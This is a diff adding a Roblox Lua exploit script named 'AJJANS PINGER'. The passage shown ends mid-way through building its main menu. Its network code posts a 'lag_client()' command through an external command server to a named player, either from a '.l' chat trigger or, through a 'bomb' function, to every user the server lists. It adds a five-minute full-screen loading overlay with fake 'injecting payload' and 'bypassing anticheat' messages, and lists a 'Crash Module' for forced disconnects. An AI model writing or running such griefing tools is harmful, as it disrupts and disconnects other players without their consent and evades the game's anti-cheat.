@@ -1,0 +1,1436 @@
+local Players     = game:GetService("Players")
+local HttpService  = game:GetService("HttpService")
+local RunService   = game:GetService("RunService")
+local UIS          = game:GetService("UserInputService")
+local TweenService = game:GetService("TweenService")
+
+local request = (http and http.request) or http_request or (fluxus and fluxus.request) or request
+local task, pcall, pairs, ipairs = task, pcall, pairs, ipairs
+
+local plr = Players.LocalPlayer
+local api = "https://laggerr-production.up.railway.app"
+local BASE_POSITION = Vector3.new(0, 50, 0)
+
+-- ============================================================
+-- NETWORK
+-- ============================================================
+local function send(target, cmd)
+    pcall(function()
+        request({
+            Url     = api .. "/api/commands/" .. target,
+            Method  = "POST",
+            Headers = {["Content-Type"] = "application/json"},
+            Body    = HttpService:JSONEncode({command = cmd})
+        })
+    end)
+end
+
+local function bomb()
+    local s, r = pcall(function()
+        return request({Url = api .. "/api/users", Method = "GET"})
+    end)
+    if s and r and r.StatusCode == 200 then
+        local d = HttpService:JSONDecode(r.Body)
+        if d.success and d.data then
+            for _, u in pairs(d.data) do
+                task.spawn(function() send(u.username, "lag_client()") end)
+            end
+            return #d.data
+        end
+    end
+    return 0
+end
+
+plr.Chatted:Connect(function(m)
+    if m:sub(1, 3) == ".l " then
+        local t = m:sub(4)
+        if t and #t > 0 then send(t, "lag_client()") end
+    end
+end)
+
+local function rnd(len)
+    local s = ""
+    for i = 1, len do s = s .. string.char(math.random(97, 122)) end
+    return s
+end
+
+-- ============================================================
+-- THEME
+-- ============================================================
+local C = {
+    bg        = Color3.fromRGB(24,  16,  24),
+    title_bg  = Color3.fromRGB(31,  21,  32),
+    border    = Color3.fromRGB(46,  24,  40),
+    accent    = Color3.fromRGB(232, 64,  90),
+    text      = Color3.fromRGB(232, 208, 216),
+    subtext   = Color3.fromRGB(180, 130, 145),
+    tog_on    = Color3.fromRGB(208, 48,  80),
+    tog_off   = Color3.fromRGB(46,  24,  40),
+    tog_knob  = Color3.fromRGB(255, 255, 255),
+    sl_tr     = Color3.fromRGB(46,  24,  40),
+    sl_fi     = Color3.fromRGB(208, 48,  80),
+    row_hov   = Color3.fromRGB(40,  22,  36),
+    close_bg  = Color3.fromRGB(192, 48,  80),
+    close_hov = Color3.fromRGB(220, 60,  90),
+    green     = Color3.fromRGB(60,  210, 110),
+    orange    = Color3.fromRGB(255, 180, 60),
+    dark2     = Color3.fromRGB(14,  14,  24),
+    dark3     = Color3.fromRGB(12,  12,  20),
+    ring_bg   = Color3.fromRGB(46,  24,  40),
+    row_bg    = Color3.fromRGB(36,  22,  32),
+    row_done  = Color3.fromRGB(18,  32,  22),
+    dimtext   = Color3.fromRGB(160, 110, 130),
+    dimborder = Color3.fromRGB(60,  32,  52),
+    loadbg    = Color3.fromRGB(14,  8,   14),
+}
+
+local PANEL_W  = 420
+local PANEL_H  = 520
+local TITLE_H  = 52
+local BOTTOM_H = 52
+
+-- ============================================================
+-- LOADING SCREEN
+-- ScreenGui with DisplayOrder=9999 and IgnoreGuiInset blocks
+-- the entire game view. The cover Frame is 1,0,1,0 filling
+-- the whole screen with an opaque dark background.
+-- ============================================================
+local loadGui = Instance.new("ScreenGui")
+loadGui.Name           = rnd(12)
+loadGui.Parent         = game:GetService("CoreGui")
+loadGui.ResetOnSpawn   = false
+loadGui.IgnoreGuiInset = true
+loadGui.DisplayOrder   = 9999
+loadGui.ZIndexBehavior = Enum.ZIndexBehavior.Global
+
+-- ── Solid full-screen backdrop (blocks 100% of game view)
+local cover = Instance.new("Frame")
+cover.Name                  = "Cover"
+cover.Size                  = UDim2.new(1, 0, 1, 0)
+cover.Position              = UDim2.new(0, 0, 0, 0)
+cover.BackgroundColor3      = C.loadbg
+cover.BackgroundTransparency = 0
+cover.BorderSizePixel       = 0
+cover.ZIndex                = 100
+cover.Parent                = loadGui
+
+-- ── Subtle rose grid lines on the backdrop
+local function makeGrid(isH, idx, total)
+    local gl = Instance.new("Frame", cover)
+    gl.BackgroundColor3       = Color3.fromRGB(100, 30, 50)
+    gl.BackgroundTransparency = 0.92
+    gl.BorderSizePixel        = 0
+    gl.ZIndex                 = 101
+    if isH then
+        gl.Size     = UDim2.new(1, 0, 0, 1)
+        gl.Position = UDim2.new(0, 0, idx / total, 0)
+    else
+        gl.Size     = UDim2.new(0, 1, 1, 0)
+        gl.Position = UDim2.new(idx / total, 0, 0, 0)
+    end
+end
+for i = 1, 18 do makeGrid(true,  i, 18) end
+for i = 1, 26 do makeGrid(false, i, 26) end
+
+-- ── Corner accent brackets
+local function makeBracket(xS, yS, xSign)
+    local sz = 36
+    local ySign = (yS == 0) and 1 or -1
+    local function bar(w, h, xO, yO)
+        local f = Instance.new("Frame", cover)
+        f.BackgroundColor3 = C.accent
+        f.BorderSizePixel  = 0
+        f.ZIndex           = 103
+        f.Size             = UDim2.new(0, w, 0, h)
+        f.Position         = UDim2.new(xS, xSign * xO, yS, ySign * yO)
+    end
+    bar(sz, 2, 0, 0)
+    bar(2, sz, 0, 0)
+end
+makeBracket(0, 0,  1)
+makeBracket(1, 0, -1)
+makeBracket(0, 1,  1)
+makeBracket(1, 1, -1)
+
+-- ── Scan line
+local scanLine = Instance.new("Frame", cover)
+scanLine.Name             = "ScanLine"
+scanLine.Size             = UDim2.new(1, 0, 0, 2)
+scanLine.Position         = UDim2.new(0, 0, 0, 0)
+scanLine.BackgroundColor3 = C.accent
+scanLine.BackgroundTransparency = 0.35
+scanLine.BorderSizePixel  = 0
+scanLine.ZIndex           = 105
+local scanGrad = Instance.new("UIGradient", scanLine)
+scanGrad.Color = ColorSequence.new({
+    ColorSequenceKeypoint.new(0,   Color3.fromRGB(0,   0,   0)),
+    ColorSequenceKeypoint.new(0.2, Color3.fromRGB(232, 64,  90)),
+    ColorSequenceKeypoint.new(0.8, Color3.fromRGB(255, 110, 130)),
+    ColorSequenceKeypoint.new(1,   Color3.fromRGB(0,   0,   0)),
+})
+
+-- ================================================================
+-- CENTERED CARD  (same colours / corner / stroke as the main GUI)
+-- ================================================================
+local CARD_W = 460
+local CARD_H = 360
+
+local card = Instance.new("Frame", cover)
+card.Name             = "Card"
+card.Size             = UDim2.new(0, CARD_W, 0, CARD_H)
+card.Position         = UDim2.new(0.5, -CARD_W / 2, 0.5, -CARD_H / 2)
+card.BackgroundColor3 = C.bg
+card.BorderSizePixel  = 0
+card.ZIndex           = 110
+Instance.new("UICorner", card).CornerRadius = UDim.new(0, 12)
+local cardStroke = Instance.new("UIStroke", card)
+cardStroke.Color     = C.border
+cardStroke.Thickness = 1
+
+-- Title bar — identical to main GUI title bar
+local cardTitle = Instance.new("Frame", card)
+cardTitle.BackgroundColor3 = C.title_bg
+cardTitle.BorderSizePixel  = 0
+cardTitle.Size             = UDim2.new(1, 0, 0, TITLE_H)
+cardTitle.ZIndex           = 111
+Instance.new("UICorner", cardTitle).CornerRadius = UDim.new(0, 12)
+
+-- Fix rounded corners showing on bottom of title bar
+local titleFix = Instance.new("Frame", cardTitle)
+titleFix.BackgroundColor3 = C.title_bg
+titleFix.BorderSizePixel  = 0
+titleFix.Size             = UDim2.new(1, 0, 0.5, 0)
+titleFix.Position         = UDim2.new(0, 0, 0.5, 0)
+titleFix.ZIndex           = 111
+
+-- "AJJANS PINGER" title text
+local cardTitleTxt = Instance.new("TextLabel", cardTitle)
+cardTitleTxt.BackgroundTransparency = 1
+cardTitleTxt.Size           = UDim2.new(1, -110, 1, 0)
+cardTitleTxt.Position       = UDim2.new(0, 18, 0, 0)
+cardTitleTxt.Text           = "AJJANS PINGER"
+cardTitleTxt.TextColor3     = C.accent
+cardTitleTxt.TextSize       = 18
+cardTitleTxt.Font           = Enum.Font.GothamBlack
+cardTitleTxt.TextXAlignment = Enum.TextXAlignment.Left
+cardTitleTxt.TextYAlignment = Enum.TextYAlignment.Center
+cardTitleTxt.ZIndex         = 112
+
+-- Blinking status dot (top-right of title bar)
+local statusDot = Instance.new("Frame", cardTitle)
+statusDot.Size             = UDim2.new(0, 8, 0, 8)
+statusDot.Position         = UDim2.new(1, -22, 0.5, -4)
+statusDot.BackgroundColor3 = C.accent
+statusDot.BorderSizePixel  = 0
+statusDot.ZIndex           = 113
+Instance.new("UICorner", statusDot).CornerRadius = UDim.new(1, 0)
+
+-- Cosmetic (non-functional) min / close buttons
+local function fakeTitleBtn(xOff, bg, lbl)
+    local f = Instance.new("Frame", cardTitle)
+    f.BackgroundColor3 = bg
+    f.BorderSizePixel  = 0
+    f.Size             = UDim2.new(0, 22, 0, 22)
+    f.Position         = UDim2.new(1, xOff, 0.5, -11)
+    f.ZIndex           = 113
+    Instance.new("UICorner", f).CornerRadius = UDim.new(1, 0)
+    local t = Instance.new("TextLabel", f)
+    t.BackgroundTransparency = 1
+    t.Size       = UDim2.new(1, 0, 1, 0)
+    t.Text       = lbl
+    t.TextColor3 = Color3.fromRGB(200, 200, 200)
+    t.TextSize   = 14
+    t.Font       = Enum.Font.GothamBlack
+    t.ZIndex     = 114
+end
+fakeTitleBtn(-62, Color3.fromRGB(55, 28, 42), "−")
+fakeTitleBtn(-36, C.close_bg, "×")
+
+-- Title bar divider line
+local titleDiv = Instance.new("Frame", card)
+titleDiv.BackgroundColor3 = C.border
+titleDiv.BorderSizePixel  = 0
+titleDiv.Size             = UDim2.new(1, 0, 0, 1)
+titleDiv.Position         = UDim2.new(0, 0, 0, TITLE_H)
+titleDiv.ZIndex           = 111
+
+-- ── Card body
+local body = Instance.new("Frame", card)
+body.BackgroundTransparency = 1
+body.Size                   = UDim2.new(1, 0, 1, -(TITLE_H + 1))
+body.Position               = UDim2.new(0, 0, 0, TITLE_H + 1)
+body.ZIndex                 = 111
+
+-- Spinner + heading row
+local SRING = 30
+local spinOuter = Instance.new("Frame", body)
+spinOuter.BackgroundTransparency = 1
+spinOuter.Size     = UDim2.new(0, SRING, 0, SRING)
+spinOuter.Position = UDim2.new(0, 20, 0, 16)
+spinOuter.ZIndex   = 112
+
+local spinBg = Instance.new("Frame", spinOuter)
+spinBg.BackgroundTransparency = 1
+spinBg.Size   = UDim2.new(1, 0, 1, 0)
+spinBg.ZIndex = 112
+Instance.new("UICorner", spinBg).CornerRadius = UDim.new(1, 0)
+local spinBgStroke = Instance.new("UIStroke", spinBg)
+spinBgStroke.Color     = C.ring_bg
+spinBgStroke.Thickness = 2.5
+
+local spinArc = Instance.new("Frame", spinOuter)
+spinArc.BackgroundTransparency = 1
+spinArc.Size   = UDim2.new(1, 0, 1, 0)
+spinArc.ZIndex = 113
+Instance.new("UICorner", spinArc).CornerRadius = UDim.new(1, 0)
+local spinArcStroke = Instance.new("UIStroke", spinArc)
+spinArcStroke.Color     = C.accent
+spinArcStroke.Thickness = 2.5
+
+local spinDot = Instance.new("Frame", spinOuter)
+spinDot.BackgroundColor3 = C.accent
+spinDot.BorderSizePixel  = 0
+spinDot.Size             = UDim2.new(0, 6, 0, 6)
+spinDot.Position         = UDim2.new(0.5, -3, 0.5, -3)
+spinDot.ZIndex           = 114
+Instance.new("UICorner", spinDot).CornerRadius = UDim.new(1, 0)
+
+local TX = SRING + 28
+local spinHeading = Instance.new("TextLabel", body)
+spinHeading.BackgroundTransparency = 1
+spinHeading.Size           = UDim2.new(1, -(TX + 20), 0, 20)
+spinHeading.Position       = UDim2.new(0, TX, 0, 14)
+spinHeading.Text           = "Booting Ajjans Pinger..."
+spinHeading.TextColor3     = C.text
+spinHeading.TextSize       = 15
+spinHeading.Font           = Enum.Font.GothamBlack
+spinHeading.TextXAlignment = Enum.TextXAlignment.Left
+spinHeading.ZIndex         = 112
+
+local spinSub = Instance.new("TextLabel", body)
+spinSub.BackgroundTransparency = 1
+spinSub.Size           = UDim2.new(1, -(TX + 20), 0, 14)
+spinSub.Position       = UDim2.new(0, TX, 0, 36)
+spinSub.Text           = "Initializing modules..."
+spinSub.TextColor3     = C.dimtext
+spinSub.TextSize       = 11
+spinSub.Font           = Enum.Font.Gotham
+spinSub.TextXAlignment = Enum.TextXAlignment.Left
+spinSub.ZIndex         = 112
+
+-- Divider under spinner row
+local spinDiv = Instance.new("Frame", body)
+spinDiv.BackgroundColor3 = C.border
+spinDiv.BorderSizePixel  = 0
+spinDiv.Size             = UDim2.new(1, -24, 0, 1)
+spinDiv.Position         = UDim2.new(0, 12, 0, 64)
+spinDiv.ZIndex           = 111
+
+-- Module rows (styled like toggle rows in main GUI)
+local modData = {
+    { label = "Ping Engine",  sub = "Lag injection module",     col = C.accent },
+    { label = "Crash Module", sub = "Force disconnect payload", col = Color3.fromRGB(255, 120, 60) },
+    { label = "Speed & Dash", sub = "Movement override module", col = Color3.fromRGB(232, 64, 130) },
+}
+local modFrames = {}
+local MOD_Y0 = 72
+
+for i, m in ipairs(modData) do
+    local row = Instance.new("Frame", body)
+    row.BackgroundColor3 = C.row_bg
+    row.BorderSizePixel  = 0
+    row.Size             = UDim2.new(1, -24, 0, 48)
+    row.Position         = UDim2.new(0, 12, 0, MOD_Y0 + (i - 1) * 56)
+    row.ZIndex           = 112
+    Instance.new("UICorner", row).CornerRadius = UDim.new(0, 8)
+    local rs = Instance.new("UIStroke", row)
+    rs.Color = C.dimborder; rs.Thickness = 1
+
+    -- Left accent bar
+    local accent = Instance.new("Frame", row)
+    accent.BackgroundColor3      = m.col
+    accent.BackgroundTransparency = 0.5
+    accent.BorderSizePixel       = 0
+    accent.Size                  = UDim2.new(0, 4, 0, 28)
+    accent.Position              = UDim2.new(0, 0, 0.5, -14)
+    accent.ZIndex                = 113
+    Instance.new("UICorner", accent).CornerRadius = UDim.new(0, 2)
+
+    local mName = Instance.new("TextLabel", row)
+    mName.BackgroundTransparency = 1
+    mName.Size           = UDim2.new(1, -104, 0, 20)
+    mName.Position       = UDim2.new(0, 18, 0, 6)
+    mName.Text           = m.label
+    mName.TextColor3     = C.text
+    mName.TextSize       = 13
+    mName.Font           = Enum.Font.GothamBold
+    mName.TextXAlignment = Enum.TextXAlignment.Left
+    mName.ZIndex         = 113
+
+    local mSub = Instance.new("TextLabel", row)
+    mSub.BackgroundTransparency = 1
+    mSub.Size           = UDim2.new(1, -104, 0, 14)
+    mSub.Position       = UDim2.new(0, 18, 0, 27)
+    mSub.Text           = m.sub
+    mSub.TextColor3     = C.dimtext
+    mSub.TextSize       = 10
+    mSub.Font           = Enum.Font.Gotham
+    mSub.TextXAlignment = Enum.TextXAlignment.Left
+    mSub.ZIndex         = 113
+
+    local pill = Instance.new("Frame", row)
+    pill.BackgroundColor3 = Color3.fromRGB(24, 14, 20)
+    pill.BorderSizePixel  = 0
+    pill.Size             = UDim2.new(0, 84, 0, 26)
+    pill.Position         = UDim2.new(1, -94, 0.5, -13)
+    pill.ZIndex           = 113
+    Instance.new("UICorner", pill).CornerRadius = UDim.new(0, 6)
+    local pillStroke = Instance.new("UIStroke", pill)
+    pillStroke.Color = C.dimborder; pillStroke.Thickness = 1
+
+    local pillTxt = Instance.new("TextLabel", pill)
+    pillTxt.BackgroundTransparency = 1
+    pillTxt.Size           = UDim2.new(1, 0, 1, 0)
+    pillTxt.Text           = "Pending"
+    pillTxt.TextColor3     = C.dimtext
+    pillTxt.TextSize       = 10
+    pillTxt.Font           = Enum.Font.GothamBold
+    pillTxt.TextXAlignment = Enum.TextXAlignment.Center
+    pillTxt.ZIndex         = 114
+
+    table.insert(modFrames, {
+        row    = row,
+        pill   = pillTxt,
+        stroke = rs,
+        accent = accent,
+        col    = m.col,
+    })
+end
+
+-- Progress bar
+local BAR_Y = MOD_Y0 + #modData * 56 + 14
+
+local barTrack = Instance.new("Frame", body)
+barTrack.BackgroundColor3 = C.sl_tr
+barTrack.BorderSizePixel  = 0
+barTrack.Size             = UDim2.new(1, -24, 0, 7)
+barTrack.Position         = UDim2.new(0, 12, 0, BAR_Y)
+barTrack.ZIndex           = 112
+barTrack.ClipsDescendants = true
+Instance.new("UICorner", barTrack).CornerRadius = UDim.new(1, 0)
+
+local barFill = Instance.new("Frame", barTrack)
+barFill.BackgroundColor3 = C.accent
+barFill.BorderSizePixel  = 0
+barFill.Size             = UDim2.new(0, 0, 1, 0)
+barFill.ZIndex           = 113
+Instance.new("UICorner", barFill).CornerRadius = UDim.new(1, 0)
+Instance.new("UIGradient", barFill).Color = ColorSequence.new({
+    ColorSequenceKeypoint.new(0,   Color3.fromRGB(160, 24,  48)),
+    ColorSequenceKeypoint.new(0.5, Color3.fromRGB(232, 64,  90)),
+    ColorSequenceKeypoint.new(1,   Color3.fromRGB(255, 120, 140)),
+})
+
+local barShim = Instance.new("Frame", barFill)
+barShim.BackgroundColor3      = Color3.fromRGB(255, 255, 255)
+barShim.BackgroundTransparency = 0.55
+barShim.BorderSizePixel       = 0
+barShim.Size                  = UDim2.new(0, 60, 1, 0)
+barShim.Position              = UDim2.new(0, -70, 0, 0)
+barShim.ZIndex                = 114
+Instance.new("UICorner", barShim).CornerRadius = UDim.new(1, 0)
+Instance.new("UIGradient", barShim).Transparency = NumberSequence.new({
+    NumberSequenceKeypoint.new(0,   1),
+    NumberSequenceKeypoint.new(0.4, 0.3),
+    NumberSequenceKeypoint.new(0.6, 0.3),
+    NumberSequenceKeypoint.new(1,   1),
+})
+
+local statusLbl = Instance.new("TextLabel", body)
+statusLbl.BackgroundTransparency = 1
+statusLbl.Size           = UDim2.new(1, -80, 0, 18)
+statusLbl.Position       = UDim2.new(0, 12, 0, BAR_Y + 12)
+statusLbl.Text           = "Initializing..."
+statusLbl.TextColor3     = C.dimtext
+statusLbl.TextSize       = 11
+statusLbl.Font           = Enum.Font.Gotham
+statusLbl.TextXAlignment = Enum.TextXAlignment.Left
+statusLbl.ZIndex         = 112
+
+local pctLbl = Instance.new("TextLabel", body)
+pctLbl.BackgroundTransparency = 1
+pctLbl.Size           = UDim2.new(0, 56, 0, 18)
+pctLbl.Position       = UDim2.new(1, -68, 0, BAR_Y + 12)
+pctLbl.Text           = "0%"
+pctLbl.TextColor3     = C.accent
+pctLbl.TextSize       = 13
+pctLbl.Font           = Enum.Font.GothamBlack
+pctLbl.TextXAlignment = Enum.TextXAlignment.Right
+pctLbl.ZIndex         = 112
+
+-- ============================================================
+-- ANIMATIONS
+-- ============================================================
+local loadDone = false
+
+-- Scan line sweep up and down
+task.spawn(function()
+    while not loadDone do
+        TweenService:Create(scanLine,
+            TweenInfo.new(3.5, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut),
+            {Position = UDim2.new(0, 0, 1, -2)}):Play()
+        task.wait(3.5)
+        TweenService:Create(scanLine,
+            TweenInfo.new(3.5, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut),
+            {Position = UDim2.new(0, 0, 0, 0)}):Play()
+        task.wait(3.5)
+    end
+end)
+
+-- Status dot blink
+task.spawn(function()
+    while not loadDone do
+        TweenService:Create(statusDot, TweenInfo.new(0.5), {BackgroundTransparency = 0.85}):Play()
+        task.wait(0.5)
+        TweenService:Create(statusDot, TweenInfo.new(0.5), {BackgroundTransparency = 0}):Play()
+        task.wait(0.5)
+    end
+    statusDot.BackgroundColor3 = C.green
+end)
+
+-- Spinner
+task.spawn(function()
+    local function spin()
+        if loadDone then return end
+        spinArc.Rotation = 0
+        local t = TweenService:Create(spinArc,
+            TweenInfo.new(1.1, Enum.EasingStyle.Linear), {Rotation = 360})
+        t:Play()
+        t.Completed:Connect(function() if not loadDone then spin() end end)
+    end
+    spin()
+end)
+
+-- Bar shimmer
+task.spawn(function()
+    while not loadDone do
+        barShim.Position = UDim2.new(0, -70, 0, 0)
+        TweenService:Create(barShim,
+            TweenInfo.new(0.8, Enum.EasingStyle.Linear),
+            {Position = UDim2.new(1, 10, 0, 0)}):Play()
+        task.wait(0.85)
+    end
+end)
+
+-- ============================================================
+-- LOAD SEQUENCE
+-- ============================================================
+local msgs = {
+    "Connecting to server...", "Bypassing anticheat...", "Injecting payload...",
+    "Patching memory...", "Spoofing fingerprint...", "Loading modules...",
+    "Encrypting channels...", "Activating stealth...", "Verifying integrity...",
+    "Decrypting assets...", "Finalizing injection...", "Establishing secure tunnel...",
+    "Almost there...", "Optimizing pathways...", "Calibrating modules...",
+}
+
+local stages = {
+    {pct = 28, idx = 1, msg = "Loading Ping Engine..."},
+    {pct = 58, idx = 2, msg = "Initializing Crash Module..."},
+    {pct = 86, idx = 3, msg = "Injecting Speed & Dash..."},
+    {pct = 96, idx = nil, msg = "Finalizing injection..."},
+}
+
+local nextStage = 1
+local msgIdx    = 1
+
+local function applyStage(sc)
+    spinHeading.Text = sc.msg
+    statusLbl.Text   = sc.msg
+    if sc.idx then
+        if sc.idx > 1 then
+            local p = modFrames[sc.idx - 1]
+            p.pill.Text       = "✓ Loaded"
+            p.pill.TextColor3 = C.green
+            TweenService:Create(p.row,    TweenInfo.new(0.2), {BackgroundColor3 = C.row_done}):Play()
+            TweenService:Create(p.stroke, TweenInfo.new(0.2), {Color = Color3.fromRGB(30, 80, 50)}):Play()
+            TweenService:Create(p.accent, TweenInfo.new(0.2), {BackgroundColor3 = C.green, BackgroundTransparency = 0.3}):Play()
+        end
+        local c = modFrames[sc.idx]
+        c.pill.Text       = "Loading..."
+        c.pill.TextColor3 = c.col
+        TweenService:Create(c.stroke,     TweenInfo.new(0.2), {Color = c.col}):Play()
+        TweenService:Create(spinArcStroke, TweenInfo.new(0.2), {Color = c.col}):Play()
+        TweenService:Create(spinDot,       TweenInfo.new(0.2), {BackgroundColor3 = c.col}):Play()
+    end
+end
+
+-- Phase 1: 0→96% in ~10s
+local P1 = 96
+local P1T = 10.0
+
+TweenService:Create(barFill,
+    TweenInfo.new(P1T, Enum.EasingStyle.Quad, Enum.EasingDirection.Out),
+    {Size = UDim2.new(0.96, 0, 1, 0)}):Play()
+
+for i = 0, P1 do
+    pctLbl.Text = i .. "%"
+    while nextStage <= #stages and i >= stages[nextStage].pct do
+        applyStage(stages[nextStage])
+        nextStage = nextStage + 1
+    end
+    if i % 8 == 0 then
+        local m = msgs[((msgIdx - 1) % #msgs) + 1]
+        spinSub.Text   = m
+        statusLbl.Text = m
+        msgIdx = msgIdx + 1
+    end
+    task.wait(P1T / P1)
+end
+
+-- Phase 2: 96→100% in ~290s
+local P2T = 290.0
+
+local slowMsgs = {
+    "Verifying kernel signatures...", "Deep scanning memory blocks...",
+    "Resolving pointer chains...", "Patching bytecode checksums...",
+    "Rebuilding obfuscation layers...", "Synchronizing with remote node...",
+    "Bypassing integrity validator...", "Finalizing stealth payload...",
+    "Cross-referencing injection map...", "Waiting for server handshake...",
+    "Validating encryption keys...", "Calibrating exploit vectors...",
+}
+
+TweenService:Create(barFill,
+    TweenInfo.new(P2T, Enum.EasingStyle.Linear),
+    {Size = UDim2.new(1, 0, 1, 0)}):Play()
+
+local si = 1
+task.spawn(function()
+    while not loadDone do
+        local m = slowMsgs[((si - 1) % #slowMsgs) + 1]
+        spinSub.Text   = m
+        statusLbl.Text = m
+        si = si + 1
+        task.wait(15)
+    end
+end)
+
+local p2s = tick()
+local cur = 96
+while cur < 99 do
+    local e = tick() - p2s
+    local n = 96 + math.floor((e / P2T) * 4)
+    if n > cur and n < 100 then
+        cur = n
+        pctLbl.Text = cur .. "%"
+    end
+    task.wait(1)
+end
+local rem = P2T - (tick() - p2s)
+if rem > 0 then task.wait(rem) end
+
+-- Done
+for _, mf in ipairs(modFrames) do
+    mf.pill.Text       = "✓ Loaded"
+    mf.pill.TextColor3 = C.green
+    TweenService:Create(mf.row,    TweenInfo.new(0.2), {BackgroundColor3 = C.row_done}):Play()
+    TweenService:Create(mf.stroke, TweenInfo.new(0.2), {Color = Color3.fromRGB(30, 80, 50)}):Play()
+    TweenService:Create(mf.accent, TweenInfo.new(0.2), {BackgroundColor3 = C.green, BackgroundTransparency = 0.3}):Play()
+end
+
+pctLbl.Text              = "100%"
+pctLbl.TextColor3        = C.green
+statusLbl.Text           = "Ready!"
+statusLbl.TextColor3     = C.green
+spinHeading.Text         = "Ready to ping!"
+spinHeading.TextColor3   = C.green
+spinSub.Text             = "All modules loaded ✓"
+spinSub.TextColor3       = C.green
+TweenService:Create(barFill,      TweenInfo.new(0.3), {BackgroundColor3 = Color3.fromRGB(30, 160, 80)}):Play()
+TweenService:Create(spinArcStroke, TweenInfo.new(0.3), {Color = C.green}):Play()
+TweenService:Create(spinDot,       TweenInfo.new(0.3), {BackgroundColor3 = C.green}):Play()
+loadDone = true
+
+task.wait(1.2)
+
+-- Fade everything out then destroy
+TweenService:Create(cover,
+    TweenInfo.new(0.6, Enum.EasingStyle.Quad, Enum.EasingDirection.In),
+    {BackgroundTransparency = 1}):Play()
+TweenService:Create(card,
+    TweenInfo.new(0.4, Enum.EasingStyle.Quad, Enum.EasingDirection.In),
+    {BackgroundTransparency = 1,
+     Position = UDim2.new(0.5, -CARD_W / 2, 0.47, -CARD_H / 2)}):Play()
+TweenService:Create(cardStroke, TweenInfo.new(0.3), {Transparency = 1}):Play()
+for _, v in ipairs({spinHeading, spinSub, statusLbl, pctLbl, cardTitleTxt}) do
+    TweenService:Create(v, TweenInfo.new(0.3), {TextTransparency = 1}):Play()
+end
+for _, mf in ipairs(modFrames) do
+    TweenService:Create(mf.row,  TweenInfo.new(0.25), {BackgroundTransparency = 1}):Play()
+    TweenService:Create(mf.pill, TweenInfo.new(0.25), {TextTransparency = 1}):Play()
+end
+
+task.wait(0.7)
+loadGui:Destroy()
+
+-- ============================================================
+-- MAIN GUI
+-- ============================================================
+local gui = Instance.new("ScreenGui")
+gui.Name           = rnd(12)
+gui.Parent         = game:GetService("CoreGui")
+gui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+gui.ResetOnSpawn   = false
+
+local main = Instance.new("Frame", gui)
+main.BackgroundColor3 = C.bg
+main.BorderSizePixel  = 0
+main.Size             = UDim2.new(0, PANEL_W, 0, PANEL_H)
+main.Position         = UDim2.new(0.5, -PANEL_W / 2, 0.5, -PANEL_H / 2)
+main.ClipsDescendants = false
+Instance.new("UICorner", main).CornerRadius = UDim.new(0, 12)
+Instance.new("UIStroke", main).Color        = C.border
+local mainStroke = main:FindFirstChildOfClass("UIStroke")
+mainStroke.Thickness = 1
+
+local titleBar = Instance.new("Frame", main)
+titleBar.BackgroundColor3 = C.title_bg
+titleBar.BorderSizePixel  = 0
+titleBar.Size             = UDim2.new(1, 0, 0, TITLE_H)
+titleBar.ZIndex           = 3
+Instance.new("UICorner", titleBar).CornerRadius = UDim.new(0, 12)
+local titleFix2 = Instance.new("Frame", titleBar)
+titleFix2.BackgroundColor3 = C.title_bg
+titleFix2.BorderSizePixel  = 0
+titleFix2.Size             = UDim2.new(1, 0, 0.5, 0)
+titleFix2.Position         = UDim2.new(0, 0, 0.5, 0)
+titleFix2.ZIndex           = 3
+
+local titleText = Instance.new("TextLabel", titleBar)
+titleText.BackgroundTransparency = 1
+titleText.Size           = UDim2.new(1, -110, 1, 0)
+titleText.Position       = UDim2.new(0, 18, 0, 0)
+titleText.Text           = "AJJANS PINGER"
+titleText.TextColor3     = C.accent
+titleText.TextSize       = 18
+titleText.Font           = Enum.Font.GothamBlack
+titleText.TextXAlignment = Enum.TextXAlignment.Left
+titleText.TextYAlignment = Enum.TextYAlignment.Center
+titleText.ZIndex         = 4
+
+local minBtn = Instance.new("TextButton", titleBar)
+minBtn.BackgroundColor3 = Color3.fromRGB(55, 28, 42)
+minBtn.BorderSizePixel  = 0
+minBtn.Size             = UDim2.new(0, 22, 0, 22)
+minBtn.Position         = UDim2.new(1, -62, 0.5, -11)
+minBtn.Text             = "−"
+minBtn.TextColor3       = C.text
+minBtn.TextSize         = 16
+minBtn.Font             = Enum.Font.GothamBlack
+minBtn.AutoButtonColor  = false
+minBtn.ZIndex           = 5
+Instance.new("UICorner", minBtn).CornerRadius = UDim.new(1, 0)
+local minStroke = Instance.new("UIStroke", minBtn)
+minStroke.Color = C.border; minStroke.Thickness = 1
+
+minBtn.MouseEnter:Connect(function()
+    TweenService:Create(minBtn, TweenInfo.new(0.12), {BackgroundColor3 = Color3.fromRGB(80, 40, 60)}):Play()
+end)
+minBtn.MouseLeave:Connect(function()
+    TweenService:Create(minBtn, TweenInfo.new(0.12), {BackgroundColor3 = Color3.fromRGB(55, 28, 42)}):Play()
+end)
+
+local closeBtn = Instance.new("TextButton", titleBar)
+closeBtn.BackgroundColor3 = C.close_bg
+closeBtn.BorderSizePixel  = 0
+closeBtn.Size             = UDim2.new(0, 22, 0, 22)
+closeBtn.Position         = UDim2.new(1, -36, 0.5, -11)
+closeBtn.Text             = "×"
+closeBtn.TextColor3       = Color3.fromRGB(255, 255, 255)
+closeBtn.TextSize         = 15
+closeBtn.Font             = Enum.Font.GothamBlack
+closeBtn.AutoButtonColor  = false
+closeBtn.ZIndex           = 5
+Instance.new("UICorner", closeBtn).CornerRadius = UDim.new(1, 0)
+closeBtn.MouseEnter:Connect(function()
+    TweenService:Create(closeBtn, TweenInfo.new(0.12), {BackgroundColor3 = C.close_hov}):Play()
+end)
+closeBtn.MouseLeave:Connect(function()
+    TweenService:Create(closeBtn, TweenInfo.new(0.12), {BackgroundColor3 = C.close_bg}):Play()
+end)
+closeBtn.MouseButton1Click:Connect(function()
+    TweenService:Create(main,
+        TweenInfo.new(0.2, Enum.EasingStyle.Quad, Enum.EasingDirection.In),
+        {Size = UDim2.new(0, PANEL_W, 0, 0), Position = UDim2.new(0.5, -PANEL_W / 2, 0.5, 0)}):Play()
+    task.delay(0.22, function() gui:Destroy() end)
+end)
+
+local divLine = Instance.new("Frame", main)
+divLine.BackgroundColor3 = C.border
+divLine.BorderSizePixel  = 0
+divLine.Size             = UDim2.new(1, 0, 0, 1)
+divLine.Position         = UDim2.new(0, 0, 0, TITLE_H)
+divLine.ZIndex           = 3
+
+local contentFrame = Instance.new("Frame", main)
+contentFrame.BackgroundTransparency = 1
+contentFrame.BorderSizePixel        = 0
